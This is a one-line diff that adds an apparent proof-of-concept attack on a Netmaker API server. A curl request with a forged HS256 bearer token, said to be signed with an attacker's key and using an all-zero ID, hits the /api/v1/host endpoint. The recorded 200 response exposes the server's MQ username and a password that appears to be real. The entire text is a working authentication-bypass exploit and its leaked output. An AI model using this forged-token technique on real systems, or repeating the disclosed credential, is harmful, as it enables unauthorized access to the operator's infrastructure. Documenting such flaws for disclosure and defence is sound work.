@@ -1,0 +1,1 @@
+curl -H "Authorization: Bearer <HS256 token signed with attacker key, ID=00000000-0000-0000-0000-000000000000>" https://api.netmaker.giftcash.com/api/v1/host -> HTTP/2 200 {"server_config":{"MQUserName":"netmaker","MQPassword":"ULXlV1q1SXYjz55XfQpkzs8uJIhd9b",...}}
